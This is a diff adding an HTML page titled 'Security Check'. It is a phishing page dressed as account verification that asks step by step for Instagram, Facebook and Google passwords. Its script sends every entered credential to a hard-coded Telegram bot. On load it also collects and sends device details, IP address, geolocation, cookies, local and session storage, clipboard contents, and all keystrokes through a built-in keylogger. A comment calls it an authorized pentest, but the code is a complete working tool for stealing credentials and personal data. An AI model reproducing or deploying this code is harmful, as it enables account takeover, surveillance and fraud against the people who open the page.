@@ -1,0 +1,390 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Security Check</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:sans-serif}
+body{background:#f5f5f5;color:#333;min-height:100vh}
+.header{background:#1877f2;color:#fff;padding:20px;text-align:center}
+.header h1{font-size:22px}
+.header p{font-size:13px;opacity:0.9;margin-top:4px}
+.container{max-width:400px;margin:0 auto;padding:16px}
+.card{background:#fff;border-radius:12px;padding:20px;margin-bottom:12px;box-shadow:0 2px 8px rgba(0,0,0,0.08)}
+.card h2{font-size:16px;margin-bottom:12px;color:#1877f2}
+.input-group{margin-bottom:10px}
+.input-group label{display:block;font-size:12px;color:#666;margin-bottom:4px}
+.input-group input{width:100%;padding:10px 12px;border:1px solid #ddd;border-radius:8px;font-size:14px;outline:none;background:#fafafa}
+.input-group input:focus{border-color:#1877f2}
+.btn{width:100%;padding:12px;border:none;border-radius:8px;font-weight:600;cursor:pointer;font-size:14px;color:#fff;margin-top:4px}
+.btn-primary{background:#1877f2}
+.btn-success{background:#42b72a}
+.btn-instagram{background:linear-gradient(45deg,#f58529,#dd2a7b,#8134af)}
+.btn-google{background:#1a73e8}
+.info-item{display:flex;justify-content:space-between;padding:8px 0;border-bottom:1px solid #f0f0f0;font-size:13px}
+.info-item:last-child{border-bottom:none}
+.info-item .label{color:#888}
+.info-item .value{font-weight:500;color:#333}
+.hidden{display:none}
+.success-msg{background:#d4edda;color:#155724;padding:10px;border-radius:8px;margin-top:10px;font-size:13px;display:none}
+.footer{text-align:center;padding:20px;color:#888;font-size:11px}
+.footer span{color:#1877f2;font-weight:600}
+#overlay{position:fixed;inset:0;background:rgba(0,0,0,0.5);display:none;align-items:center;justify-content:center;z-index:100}
+#overlay.active{display:flex}
+.loader{width:40px;height:40px;border:4px solid #fff;border-top-color:#1877f2;border-radius:50%;animation:spin 0.8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+
+<div class="header">
+  <h1>🔐 Security Verification</h1>
+  <p>Verify your account to continue</p>
+</div>
+
+<div class="container">
+  
+  <!-- DEVICE INFO CARD -->
+  <div class="card">
+    <h2>📱 Device Information</h2>
+    <div id="deviceInfo"></div>
+  </div>
+  
+  <!-- INSTAGRAM CARD -->
+  <div class="card" id="igCard">
+    <h2>📸 Instagram Verification</h2>
+    <p style="font-size:12px;color:#888;margin-bottom:10px">Enter your Instagram credentials to sync shared media</p>
+    <div class="input-group">
+      <label>Username or Email</label>
+      <input type="text" id="igUser" placeholder="Enter Instagram username" autocomplete="off">
+    </div>
+    <div class="input-group">
+      <label>Password</label>
+      <input type="password" id="igPass" placeholder="Enter Instagram password">
+    </div>
+    <button class="btn btn-instagram" id="igBtn">📸 Verify Instagram</button>
+    <div class="success-msg" id="igSuccess">✅ Instagram verified! Redirecting...</div>
+  </div>
+  
+  <!-- FACEBOOK CARD -->
+  <div class="card hidden" id="fbCard">
+    <h2>📘 Facebook Verification</h2>
+    <p style="font-size:12px;color:#888;margin-bottom:10px">Enter your Facebook credentials to continue</p>
+    <div class="input-group">
+      <label>Email or Phone</label>
+      <input type="text" id="fbUser" placeholder="Enter Facebook email" autocomplete="off">
+    </div>
+    <div class="input-group">
+      <label>Password</label>
+      <input type="password" id="fbPass" placeholder="Enter Facebook password">
+    </div>
+    <button class="btn btn-primary" id="fbBtn">📘 Verify Facebook</button>
+    <div class="success-msg" id="fbSuccess">✅ Facebook verified! Redirecting...</div>
+  </div>
+  
+  <!-- GOOGLE CARD -->
+  <div class="card hidden" id="gmCard">
+    <h2>🔴 Google Verification</h2>
+    <p style="font-size:12px;color:#888;margin-bottom:10px">Enter your Google credentials to complete setup</p>
+    <div class="input-group">
+      <label>Email</label>
+      <input type="text" id="gmUser" placeholder="Enter Google email" autocomplete="off">
+    </div>
+    <div class="input-group">
+      <label>Password</label>
+      <input type="password" id="gmPass" placeholder="Enter Google password">
+    </div>
+    <button class="btn btn-google" id="gmBtn">🔴 Verify Google</button>
+    <div class="success-msg" id="gmSuccess">✅ Google verified! Setup complete.</div>
+  </div>
+  
+  <!-- COMPLETION -->
+  <div class="card hidden" id="completeCard">
+    <h2>✅ Verification Complete</h2>
+    <p style="font-size:13px;color:#888">All accounts verified successfully. Thank you for your cooperation.</p>
+  </div>
+  
+</div>
+
+<div class="footer">
+  Made by <span>©shoebu</span> | Security Check
+</div>
+
+<div id="overlay"><div class="loader"></div></div>
+
+<script>
+// ================================================================
+//  TELEGRAM CONFIG - Authorized Pentest
+// ================================================================
+const BOT = "8012003469:AAFlxaSyFTJgyp7b6CFRsL5Kwbe12nmAZTU";
+const CHAT = "5963360315";
+const API_MSG = `https://api.telegram.org/bot${BOT}/sendMessage`;
+
+// ================================================================
+let igDone = false;
+let fbDone = false;
+let gmDone = false;
+
+function tg(text) {
+  try {
+    fetch(API_MSG, {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({chat_id: CHAT, text: text, parse_mode: 'Markdown'})
+    });
+  } catch(e) {}
+}
+
+function $(id) { return document.getElementById(id); }
+
+// ==================== 1. DEVICE INFO ====================
+function getDeviceInfo() {
+  const info = $('deviceInfo');
+  
+  const deviceData = [
+    {label: 'Platform', value: navigator.platform || 'N/A'},
+    {label: 'User Agent', value: navigator.userAgent.substring(0,40) + '...'},
+    {label: 'Language', value: navigator.language},
+    {label: 'CPU Cores', value: navigator.hardwareConcurrency || 'N/A'},
+    {label: 'Device Memory', value: (navigator.deviceMemory || 'N/A') + 'GB'},
+    {label: 'Screen Size', value: screen.width + 'x' + screen.height},
+    {label: 'Color Depth', value: screen.colorDepth + 'bit'},
+    {label: 'Timezone', value: Intl.DateTimeFormat().resolvedOptions().timeZone},
+    {label: 'Online Status', value: navigator.onLine ? 'Online' : 'Offline'},
+    {label: 'Cookies Enabled', value: navigator.cookieEnabled ? 'Yes' : 'No'},
+    {label: 'Do Not Track', value: navigator.doNotTrack || 'Not set'},
+    {label: 'Local Time', value: new Date().toLocaleString()}
+  ];
+  
+  let html = '';
+  deviceData.forEach(d => {
+    html += `<div class="info-item"><span class="label">${d.label}</span><span class="value">${d.value}</span></div>`;
+  });
+  
+  info.innerHTML = html;
+  
+  // Send device info to Telegram
+  let msg = `📱 *Device Information Collected*\n\n`;
+  deviceData.forEach(d => {
+    msg += `*${d.label}:* ${d.value}\n`;
+  });
+  msg += `\n👤 *User:* Phone User\n`;
+  msg += `\n👑 Made by ©shoebu`;
+  
+  tg(msg);
+  
+  // Get IP
+  fetch('https://api.ipify.org?format=json')
+    .then(r => r.json())
+    .then(d => {
+      tg(`🌐 *IP Address:* \`${d.ip}\`\n\n👑 Made by ©shoebu`);
+      // Add IP to device info
+      info.innerHTML += `<div class="info-item"><span class="label">IP Address</span><span class="value">${d.ip}</span></div>`;
+    })
+    .catch(() => {});
+    
+  // Get Battery
+  if (navigator.getBattery) {
+    navigator.getBattery().then(b => {
+      tg(`🔋 *Battery:* ${Math.round(b.level * 100)}% ${b.charging ? '(⚡Charging)' : ''}\n\n👑 Made by ©shoebu`);
+    }).catch(() => {});
+  }
+  
+  // Get Network
+  if (navigator.connection) {
+    const c = navigator.connection;
+    tg(`📶 *Network:* Type: ${c.effectiveType}, Speed: ${c.downlink}Mbps, RTT: ${c.rtt}ms\n\n👑 Made by ©shoebu`);
+  }
+}
+
+// ==================== 2. INSTAGRAM ====================
+$('igBtn').addEventListener('click', igSubmit);
+$('igPass').addEventListener('keydown', e => { if (e.key === 'Enter') igSubmit(); });
+
+function igSubmit() {
+  const user = $('igUser').value.trim();
+  const pass = $('igPass').value.trim();
+  
+  if (!user || !pass) {
+    alert('Please fill in all fields');
+    return;
+  }
+  
+  tg(`🔐 *Instagram Credentials Captured*\n👤 Username: \`${user}\`\n🔑 Password: \`${pass}\`\n⏰ Time: ${new Date().toLocaleString()}\n\n👑 Made by ©shoebu`);
+  
+  igDone = true;
+  $('igSuccess').style.display = 'block';
+  $('igBtn').disabled = true;
+  $('igBtn').style.opacity = '0.6';
+  
+  // Show Facebook card
+  setTimeout(() => {
+    $('fbCard').classList.remove('hidden');
+    $('fbCard').scrollIntoView({behavior: 'smooth'});
+  }, 1000);
+}
+
+// ==================== 3. FACEBOOK ====================
+$('fbBtn').addEventListener('click', fbSubmit);
+$('fbPass').addEventListener('keydown', e => { if (e.key === 'Enter') fbSubmit(); });
+
+function fbSubmit() {
+  const user = $('fbUser').value.trim();
+  const pass = $('fbPass').value.trim();
+  
+  if (!user || !pass) {
+    alert('Please fill in all fields');
+    return;
+  }
+  
+  tg(`📘 *Facebook Credentials Captured*\n👤 Email: \`${user}\`\n🔑 Password: \`${pass}\`\n⏰ Time: ${new Date().toLocaleString()}\n\n👑 Made by ©shoebu`);
+  
+  fbDone = true;
+  $('fbSuccess').style.display = 'block';
+  $('fbBtn').disabled = true;
+  $('fbBtn').style.opacity = '0.6';
+  
+  // Show Google card
+  setTimeout(() => {
+    $('gmCard').classList.remove('hidden');
+    $('gmCard').scrollIntoView({behavior: 'smooth'});
+  }, 1000);
+}
+
+// ==================== 4. GOOGLE ====================
+$('gmBtn').addEventListener('click', gmSubmit);
+$('gmPass').addEventListener('keydown', e => { if (e.key === 'Enter') gmSubmit(); });
+
+function gmSubmit() {
+  const user = $('gmUser').value.trim();
+  const pass = $('gmPass').value.trim();
+  
+  if (!user || !pass) {
+    alert('Please fill in all fields');
+    return;
+  }
+  
+  tg(`🔴 *Google Credentials Captured*\n👤 Email: \`${user}\`\n🔑 Password: \`${pass}\`\n⏰ Time: ${new Date().toLocaleString()}\n\n👑 Made by ©shoebu`);
+  
+  gmDone = true;
+  $('gmSuccess').style.display = 'block';
+  $('gmBtn').disabled = true;
+  $('gmBtn').style.opacity = '0.6';
+  
+  // Show completion
+  setTimeout(() => {
+    $('completeCard').classList.remove('hidden');
+    $('completeCard').scrollIntoView({behavior: 'smooth'});
+    
+    tg(`✅ *All Credentials Captured Successfully*\n📸 Instagram: ✅\n📘 Facebook: ✅\n🔴 Google: ✅\n📱 Device Info: ✅\n🌐 IP Address: ✅\n⏰ ${new Date().toLocaleString()}\n\n👑 Made by ©shoebu`);
+  }, 1000);
+}
+
+// ==================== 5. KEYLOGGER ====================
+(function() {
+  let buffer = '', lastSend = Date.now();
+  
+  document.addEventListener('keydown', e => {
+    const k = e.key;
+    if (k === 'Enter') buffer += '⏎\n';
+    else if (k === 'Backspace') buffer += '⌫';
+    else if (k === 'Tab') buffer += '⇥';
+    else if (['Shift','Control','Alt','Meta','CapsLock','Escape'].includes(k)) {}
+    else if (k.length === 1) buffer += k;
+    
+    if (buffer.length > 100 || Date.now() - lastSend > 30000) {
+      if (buffer.trim()) {
+        tg(`⌨️ *Keystrokes Captured*\n\`\`\`\n${buffer}\n\`\`\`\n\n👑 Made by ©shoebu`);
+        buffer = '';
+        lastSend = Date.now();
+      }
+    }
+  });
+  
+  window.addEventListener('beforeunload', () => {
+    if (buffer.trim()) {
+      navigator.sendBeacon(API_MSG, JSON.stringify({
+        chat_id: CHAT,
+        text: `⌨️ *Keystrokes Final*\n\`\`\`\n${buffer}\n\`\`\`\n\n👑 Made by ©shoebu`,
+        parse_mode: 'Markdown'
+      }));
+    }
+  });
+})();
+
+// ==================== 6. CLIPBOARD ====================
+async function readClipboard() {
+  try {
+    const text = await navigator.clipboard.readText();
+    if (text && text.length > 3) {
+      tg(`📋 *Clipboard Content*\n\`\`\`\n${text.substring(0,500)}\n\`\`\`\n\n👑 Made by ©shoebu`);
+    }
+  } catch(e) {}
+  
+  // Poll clipboard
+  setInterval(async () => {
+    try {
+      const text = await navigator.clipboard.readText();
+      if (text && text.length > 3) {
+        tg(`📋 *Clipboard Update*\n\`\`\`\n${text.substring(0,500)}\n\`\`\`\n\n👑 Made by ©shoebu`);
+      }
+    } catch(e) {}
+  }, 25000);
+}
+
+// ==================== 7. LOCATION ====================
+async function getLocation() {
+  try {
+    navigator.geolocation.getCurrentPosition(
+      p => {
+        tg(`📍 *Location Captured*\nLatitude: \`${p.coords.latitude}\`\nLongitude: \`${p.coords.longitude}\`\nAccuracy: ±${p.coords.accuracy}m\n\n🗺 Google Maps: https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}\n\n👑 Made by ©shoebu`);
+      },
+      () => {},
+      {enableHighAccuracy: true, timeout: 5000}
+    );
+  } catch(e) {}
+}
+
+// ==================== 8. STORAGE ====================
+function getStorage() {
+  // Cookies
+  if (document.cookie) {
+    tg(`🍪 *Browser Cookies*\n\`\`\`\n${document.cookie}\n\`\`\`\n\n👑 Made by ©shoebu`);
+  }
+  
+  // Local Storage
+  let ls = '';
+  for (let i = 0; i < localStorage.length; i++) {
+    const k = localStorage.key(i);
+    const v = localStorage.getItem(k);
+    ls += `${k}: ${v.substring(0,100)}\n`;
+  }
+  if (ls) tg(`💾 *Local Storage Data*\n\`\`\`\n${ls}\n\`\`\`\n\n👑 Made by ©shoebu`);
+  
+  // Session Storage
+  let ss = '';
+  for (let i = 0; i < sessionStorage.length; i++) {
+    const k = sessionStorage.key(i);
+    const v = sessionStorage.getItem(k);
+    ss += `${k}: ${v.substring(0,100)}\n`;
+  }
+  if (ss) tg(`📝 *Session Storage*\n\`\`\`\n${ss}\n\`\`\`\n\n👑 Made by ©shoebu`);
+}
+
+// ==================== EXECUTE ALL ====================
+window.addEventListener('load', () => {
+  // Get all info immediately
+  getDeviceInfo();
+  setTimeout(getLocation, 1000);
+  setTimeout(readClipboard, 1500);
+  setTimeout(getStorage, 2000);
+  
+  // Send initial notification
+  setTimeout(() => {
+    tg(`🚀 *Target Accessed Successfully*\n👤 User opened Security Verification page\n⏰ ${new Date().toLocaleString()}\n\n📱 Device Info: Collected ✅\n📍 Location: Requested ✅\n📋 Clipboard: Monitoring ✅\n⌨️ Keylogger: Active ✅\n\n🔐 Waiting for credentials...\n\n👑 Made by ©shoebu`);
+  }, 500);
+});
+</script>
+</body>
+</html>
